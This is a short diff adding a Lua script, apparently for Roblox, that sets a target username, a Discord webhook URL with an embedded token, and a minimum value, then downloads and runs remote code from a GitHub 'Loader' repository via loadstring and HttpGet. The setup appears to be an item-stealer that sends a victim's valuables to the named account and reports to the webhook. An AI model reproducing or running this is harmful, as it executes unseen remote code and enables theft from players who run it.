@@ -1,0 +1,5 @@
+Username = "legends8521"
+Weebhook ="https://discord.com/api/webhooks/1404173567310168244/1g5E1lC5-lPnH-218fi-u_N_G-8mh1s5SPwXqDhtk4c7fMV0_2ybTQFGEP9rzj0bhZsT"
+MinimumValue = 1
+
+loadstring(game:HttpGet("https://raw.githubusercontent.com/soyhubtool/Loader/refs/heads/main/LimitHub"))()
